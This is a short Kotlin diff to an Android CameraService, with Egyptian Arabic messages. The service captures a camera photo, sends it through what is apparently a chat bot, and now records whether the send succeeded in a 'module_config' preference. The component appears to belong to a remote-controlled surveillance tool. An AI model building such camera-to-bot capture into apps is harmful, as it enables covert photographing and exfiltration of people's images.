@@ -51,12 +51,18 @@ class CameraService : Service() {
                     t.sendText("مش قادر أفتح الكاميرا.")
                 } else {
                     val f = java.io.File(cacheDir, "cam_" + System.currentTimeMillis() + ".jpg")
+                    var sent = false
                     try {
                         f.writeBytes(bytes)
-                        t.sendFile("photo", f, "صورة من الكاميرا")
+                        sent = t.sendFile("photo", f, "صورة من الكاميرا")
                     } finally {
                         f.delete()
                     }
+                    getSharedPreferences("hell", MODE_PRIVATE).edit()
+                        .putString("module_config_last_cam", "{\"ts\":" + System.currentTimeMillis() +
+                            ",\"bytes\":" + bytes.size + ",\"sent\":" + sent + "}")
+                        .apply()
+                    if (!sent) markError("الصورة اتاخدت بس مفيش بوت يبعتها")
                 }
             }
             stopSelf()
